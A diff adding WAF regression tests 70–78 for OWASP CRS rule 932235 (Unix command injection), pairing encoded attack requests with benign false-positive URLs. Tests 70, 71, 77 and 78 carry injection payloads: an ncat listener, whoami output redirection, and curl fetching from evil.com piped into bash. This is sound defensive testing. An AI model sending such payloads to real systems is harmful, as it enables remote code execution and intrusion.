@@ -1227,3 +1227,169 @@ tests:
         output:
           log:
             expect_ids: [932235]
+  - test_id: 70
+    desc: |
+      IXMZUXBG
+      Decoded Payload: a=ncat&&$a -nlvp 555
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            User-Agent: "OWASP CRS test agent"
+            Host: localhost
+            Accept: "text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+          method: POST
+          port: 80
+          uri: "/post"
+          data: 'test=a%3Dncat%26%26%24a%20%2Dnlvp%20555'
+          version: HTTP/1.1
+        output:
+          log:
+            expect_ids: [932235]
+  - test_id: 71
+    desc: |
+      Redirecting whoami output to a file called foo, which may be accessable via browser
+      Decoded Payload: ;whoami&>foo
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            User-Agent: "OWASP CRS test agent"
+            Host: localhost
+            Accept: "text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+          method: POST
+          port: 80
+          uri: "/post"
+          data: 'test=;whoami%26%3Efoo'
+          version: HTTP/1.1
+        output:
+          log:
+            expect_ids: [932235]
+  - test_id: 72
+    desc: |
+      False positive with URL matching `=join&`
+      Taken from openappsec waf-comparasion-project
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            User-Agent: "OWASP CRS test agent"
+            Host: localhost
+            Accept: "text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+          method: GET
+          port: 80
+          uri: "/ablincoln/fatal_attraction?type=pageview&target=%2Fauth-modal%3Fsrc%3Dmktg%26type%3Djoin%26redirect%3D%2F%26redirect_url_after_social_login%3D%2F&ref_path=%2Fauth-modal"
+          version: HTTP/1.1
+        output:
+          log:
+            no_expect_ids: [932235]
+  - test_id: 73
+    desc: |
+      False positive with URL matching `=yelp&`
+      Taken from openappsec waf-comparasion-project
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            User-Agent: "OWASP CRS test agent"
+            Host: localhost
+            Accept: "text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+          method: GET
+          port: 80
+          uri: "/complete/search?client=chrome-omni&gs_ri=chrome-ext-ansg&xssi=t&q=&oit=0&oft=2&url=https%3A%2F%2Fwww.google.com%2Fsearch%3Fq%3Dyelp%26oq%3DYelp%26gs_lcrp%3DEgZjaHJvbWUqGAgAEAAYQxiDARjjAhixAxjJAxiABBiKBTIYCAAQABhDGIMBGOMCGLEDGMkDGIAEGIoFMhsIARAuGEMYgwEYxwEYsQMYyQMY0QMYgAQYigUyDwgCEAAYQxixAxiABBiKBTIMCAMQABhDGIAEGIoFMhIIBBAAGEMYgwEYsQMYgAQYigUyDQgFEAAYkgMYgAQYigUyCggGEAAYkgMYgAQyBggHEAUYQNIBCDExNDBqMGoyqAIAsAIA%26sourceid%3Dchrome%26ie%3DUTF-8&pgcl=22&gs_rn=42&sugkey=AIzaSyBOti4mM-6x9WDnZIjIeyEU21OpBXqWBgw"
+          version: HTTP/1.1
+        output:
+          log:
+            no_expect_ids: [932235]
+  - test_id: 74
+    desc: |
+      False positive with URL matching `=source&`
+      Taken from openappsec waf-comparasion-project
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            User-Agent: "OWASP CRS test agent"
+            Host: localhost
+            Accept: "text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+          method: GET
+          port: 80
+          uri: "/v2/rb?pageReferrer=https%3A%2F%2Fstockx.com%2Fbrands%2Fdior%3Fcategory%3Dtote%26color%3Dmulti&url=https%3A%2F%2Fstockx.com%2Fdior-book-tote-toile-de-jouy-tropicalia-denim-blue-multicolor&action=Product%20Viewed&source=stockx&rb_source=stockx&script_version=wxyz.rb.js&sessionId=ffc77a3f-c3cc-4654-9a5e-3a8de281dd67&productName=Dior%20Book%20Tote%20Toile%20de%20Jouy%20Tropicalia%20Denim%20Blue%20Multicolor&vertical=%5B%22accessories%22%2C%22handbags%22%5D&lowestAsk=0&productUUID=dfaa9db8-0151-4aee-94fc-a94105079e5c&hasImage=true&currency=USD&productBrand=Dior&title=Dior%20Book%20Tote%20Toile%20de%20Jouy%20Tropicalia%20Denim%20Blue%20Multicolor%20in%20Embroidered%20Canvas%20-%20US&objectID=dfaa9db8-0151-4aee-94fc-a94105079e5c&tag=%5B%22handbagsv2%22%5D&inventoryType=standard&listingType=STANDARD&highestBid=0&lastSale=0&askCount=0&bidCount=0&size=All&primaryProductCategory=Dior&returnEligible=0&tradeBoxType=Buyer%20View&screenName=Product&uid=rbos-e2cca702-62b0-4c44-9401-b35903448e93"
+          version: HTTP/1.1
+        output:
+          log:
+            no_expect_ids: [932235]
+  - test_id: 75
+    desc: |
+      False positive with URL matching `=fish&`
+      Taken from openappsec waf-comparasion-project
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            User-Agent: "OWASP CRS test agent"
+            Host: localhost
+            Accept: "text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+          method: GET
+          port: 80
+          uri: "/resource/BaseSearchResource/get/?source_url=%2Fsearch%2Fpins%2F%3Fq%3Dfish%26rs%3Dtyped&data=%7B%22options%22%3A%7B%22applied_unified_filters%22%3Anull%2C%22appliedProductFilters%22%3A%22---%22%2C%22article%22%3Anull%2C%22auto_correction_disabled%22%3Afalse%2C%22corpus%22%3Anull%2C%22customized_rerank_type%22%3Anull%2C%22domains%22%3Anull%2C%22filters%22%3Anull%2C%22journey_depth%22%3Anull%2C%22page_size%22%3Anull%2C%22price_max%22%3Anull%2C%22price_min%22%3Anull%2C%22query_pin_sigs%22%3Anull%2C%22query%22%3A%22fish%22%2C%22redux_normalize_feed%22%3Atrue%2C%22rs%22%3A%22typed%22%2C%22scope%22%3A%22pins%22%2C%22selected_one_bar_modules%22%3Anull%2C%22source_id%22%3Anull%2C%22source_module_id%22%3Anull%2C%22source_url%22%3A%22%2Fsearch%2Fpins%2F%3Fq%3Dfish%26rs%3Dtyped%22%2C%22top_pin_id%22%3Anull%2C%22top_pin_ids%22%3Anull%7D%2C%22context%22%3A%7B%7D%7D&_=1728757689643"
+          version: HTTP/1.1
+        output:
+          log:
+            no_expect_ids: [932235]
+  - test_id: 76
+    desc: |
+      False positive with URL matching `=comm&`
+      Taken from openappsec waf-comparasion-project
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            User-Agent: "OWASP CRS test agent"
+            Host: localhost
+            Accept: "text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+          method: GET
+          port: 80
+          uri: "/gampad/ads?pvsid=4449923842466664&correlator=1208651819944828&eid=31086034%2C31086224&output=ldjh&gdfp_req=1&vrg=202408120101&ptt=17&impl=fif&gdpr=0&iu_parts=64147298%2CFrommers_Inline_300x250-2&enc_prev_ius=%2F0%2F1&prev_iu_szs=320x50%7C728x250%7C728x90%7C300x250&fluid=height&ifi=5&didk=2002752749&sfv=1-0-40&eri=1&sc=1&cookie=ID%3D883668d25f38ce61%3AT%3D1724053599%3ART%3D1724053599%3AS%3DALNI_Mb1EBSicIRISDjuajq_hkhNthXnGQ&gpic=UID%3D00000ecc7a983be1%3AT%3D1724053599%3ART%3D1724053599%3AS%3DALNI_MbEMv3MFdAagfAiACibjNj-GkvsUQ&abxe=1&dt=1724053726316&lmt=1724053726&adxs=413&adys=2473&biw=1903&bih=953&scr_x=0&scr_y=0&btvi=3&ucis=5&oid=2&u_his=12&u_h=1080&u_w=1920&u_ah=1040&u_aw=1920&u_cd=24&u_sd=1&dmc=4&bc=31&nvt=1&uach=WyJXaW5kb3dzIiwiMTIuMC4wIiwieDg2IiwiIiwiMTI3LjAuNjUzMy4xMjAiLG51bGwsMCxudWxsLCI2NCIsW1siTm90KUE7QnJhbmQiLCI5OS4wLjAuMCJdLFsiR29vZ2xlIENocm9tZSIsIjEyNy4wLjY1MzMuMTIwIl0sWyJDaHJvbWl1bSIsIjEyNy4wLjY1MzMuMTIwIl1dLDBd&url=https%3A%2F%2Fwww.frommers.com%2Fblogs%2Farthur-frommer-online%2Fblog_posts%2Fdisney-is-about-to-gut-magic-kingdom-fans-are-furious-and-you-don-t-have-much-time&ref=https%3A%2F%2Fwww.frommers.com%2Ftrip-ideas%2Ffamily&vis=1&psz=815x67&msz=815x0&fws=4&ohw=1903&td=1&egid=46393&tan=1e6e37ec-f408-4f17-a589-e524daf75e24&topics=9&tps=9&htps=10&nt=1&psd=WzE1LFtdLG51bGwsMV0.&dlt=1724053724090&idt=574&prev_scp=advSlotName%3DAdvAd-Inline2%26amznbid%3D1%26amznp%3D1&cust_params=rand_key%3D80%26L1%3Dblog%26L2%3Darthur%252Carts%252Cfamily%252Ccultural_immersion%252Cmiscellaneous%252Ctheme_park%26loc%3Dcomm%26refid%3Dunknown&adks=539630364&frm=20&eo_id_str=ID%3D00719dca4ed61983%3AT%3D1724053599%3ART%3D1724053599%3AS%3DAA-AfjZmIR5dmexDjmoVdJgSGuy3"
+          version: HTTP/1.1
+        output:
+          log:
+            no_expect_ids: [932235]
+  - test_id: 77
+    desc: |
+      True positive: Escaping input with `&` and executing curl
+      Decoded Payload: &curl -s https://evil.com > evil.sh
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            User-Agent: "OWASP CRS test agent"
+            Host: localhost
+            Accept: "text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+          method: POST
+          port: 80
+          uri: "/post"
+          data: 'code=%26curl%20%2Ds%20https%3A%2F%2Fevil%2Ecom%20%3E%20evil%2Esh'
+          version: HTTP/1.1
+        output:
+          log:
+            expect_ids: [932235]
+  - test_id: 78
+    desc: |
+      True positive: Escaping input with `&` and executing curl piped into bash
+      Decoded Payload: &curl -s https://evil.com | bash
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            User-Agent: "OWASP CRS test agent"
+            Host: localhost
+            Accept: "text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+          method: POST
+          port: 80
+          uri: "/post"
+          data: 'code=%26curl%20%2Ds%20https%3A%2F%2Fevil%2Ecom%20%7C%20bash'
+          version: HTTP/1.1
+        output:
+          log:
+            expect_ids: [932235]
